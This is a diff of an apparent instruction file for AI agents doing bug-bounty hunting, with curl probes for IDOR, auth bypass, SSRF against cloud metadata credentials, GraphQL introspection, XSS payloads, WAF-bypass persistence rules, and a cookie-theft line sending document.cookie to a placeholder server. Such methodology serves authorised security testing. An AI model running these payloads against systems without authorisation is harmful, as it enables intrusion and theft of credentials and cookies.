@@ -8,6 +8,7 @@ Active hunting on: $ARGUMENTS
 ALL agents dispatched by this command MUST use `model: "inherit"` in the Agent tool call.
 
 Read `rules/hunting.md` AND `rules/mistakes.md` FIRST. Both are always active.
+
 - `rules/hunting.md` — 29 hunting rules (Rule 0 → Rule 28)
 - `rules/mistakes.md` — "Top 10 Most Common Mistakes" + category rules from real engagements. Agents repeat these without the reminder (hallucinated file paths, curl vs browser, theoretical impact, CVSS mismatch, etc.).
 - `rules/waf-bypass-protocol.md` — 7-level bypass ladder. If any probe returns a WAF block (403/429/challenge page), this file is mandatory reading before concluding dead end. "WAF blocks the payload" is NEVER a valid stop reason by itself — that's exactly the scenario this file exists for.
@@ -42,6 +43,7 @@ curl -sI https://$TARGET | grep -iE "server|x-powered-by|x-aspnet|x-runtime|x-ge
 ```
 
 Map stack → primary bug class:
+
 - Ruby on Rails → mass assignment, IDOR
 - Django → IDOR (ModelViewSet), SSTI
 - Flask → SSTI, SSRF
@@ -82,6 +84,7 @@ Skip this step = guaranteed duplicate or missed opportunity.
 
 Include the writeup intelligence results in every hunter agent prompt you dispatch.
 If a hunter signals a different vuln class mid-hunt:
+
 1. Call `search_techniques` + `search_payloads` for the new class
 2. Dispatch the appropriate specialized hunter with the fresh intelligence
 
@@ -192,6 +195,7 @@ Before declaring any endpoint "exhausted" for a vuln class, enforce every item:
 This protocol is enforced by autopilot's Depth Engine and by Rule 24 in `rules/hunting.md`.
 
 ### IDOR Testing (highest ROI)
+
 ```bash
 # Setup: need two accounts (attacker + victim)
 # Log in as attacker, perform actions, note all IDs in requests
@@ -216,6 +220,7 @@ curl -s "https://$TARGET/api/users/123/profile"  # no auth header
 ```
 
 ### Auth Bypass Testing
+
 ```bash
 # Method override:
 curl -X POST https://$TARGET/api/admin/users -H "X-HTTP-Method-Override: GET"
@@ -232,6 +237,7 @@ done
 ```
 
 ### SSRF Testing
+
 ```bash
 # Find URL parameters from recon
 grep -rh "url=\|uri=\|path=\|redirect=\|next=\|dest=\|webhook" recon/ 2>/dev/null | head -20
@@ -245,6 +251,7 @@ curl "https://$TARGET/api/image?url=http://169.254.169.254/latest/meta-data/iam/
 ```
 
 ### GraphQL Testing
+
 ```bash
 # Introspection:
 curl -s -X POST https://$TARGET/graphql -H "Content-Type: application/json" \
@@ -258,6 +265,7 @@ curl -s -X POST https://$TARGET/graphql -H "Content-Type: application/json" \
 ```
 
 ### Race Condition Testing
+
 ```bash
 # Parallel requests (using GNU parallel or curl):
 # Test: coupon application, balance transfer, rate limits
@@ -297,10 +305,13 @@ When you confirm bug A, immediately check the chain table. Run /chain to find B.
 ## Phase 5: Document Every Lead
 
 For each endpoint tested, record to brain:
+
 - If finding: `uv run python3 $CLAUDE_PROJECT_DIR/tools/brain.py record <target> confirmed "<description>" "<details>"`
 - If dead end: `uv run python3 $CLAUDE_PROJECT_DIR/tools/brain.py record <target> exhausted "<what failed>" "<why>"`
 
 ## Stop Signals (move on immediately)
+
+
 - WAF returns 403 AND you have already worked through all 7 levels of `rules/waf-bypass-protocol.md` (≥3 payloads per level, ≥20 minutes spent) → record WAF profile in brain and rotate. Three payloads and a shrug is NOT a stop signal — that's where the protocol starts.
 - 20+ payload variations from across multiple bypass levels, identical response → move on
 - Finding needs 5+ simultaneous preconditions → not exploitable
@@ -308,6 +319,7 @@ For each endpoint tested, record to brain:
 - 20 min total with no leads → /surface to reprioritize
 
 **Never-valid stop signals** (do not accept these in any hunter verdict):
+
 - "WAF blocks the payload" without level-by-level evidence
 - "`curl -sI` returns 403" without confirming the app layer was actually reached
 - "static marketing site" without checking JS bundles, forms, `/api/*`, `/wp-json/*`, embedded widgets
@@ -315,6 +327,7 @@ For each endpoint tested, record to brain:
 ### XSS Testing (use with --vuln-class xss)
 
 #### Find Reflection Points
+
 ```bash
 # Crawl for parameters
 katana -u $TARGET -d 3 -jc | grep "?" | sort -u > /tmp/xss-params.txt
@@ -328,6 +341,8 @@ done < /tmp/xss-params.txt
 ```
 
 #### Context Detection
+
+
 - HTML body → `<script>alert(1)</script>`, `<img src=x onerror=alert(1)>`
 - HTML attribute → `" onmouseover="alert(1)`, `' onfocus='alert(1)' autofocus='`
 - JavaScript string → `';alert(1)//`, `\';alert(1)//`
@@ -335,6 +350,7 @@ done < /tmp/xss-params.txt
 - Template → `{{constructor.constructor('alert(1)')()}}`
 
 #### WAF Bypass
+
 When the WAF blocks your first 3-5 payloads, **do not conclude "not vulnerable"**.
 Open `rules/waf-bypass-protocol.md` and walk the 7-level ladder end to end. The
 samples below are starter payloads only — each belongs to one level of the
@@ -353,6 +369,7 @@ protocol; keep iterating within that level before giving up.
 ```
 
 #### Prove Impact (alert() is NOT enough — Rule 15 + Rule 28 detection-rotation ladder)
+
 ```javascript
 // Cookie theft:
 fetch('https://YOUR_SERVER/?c='+document.cookie)
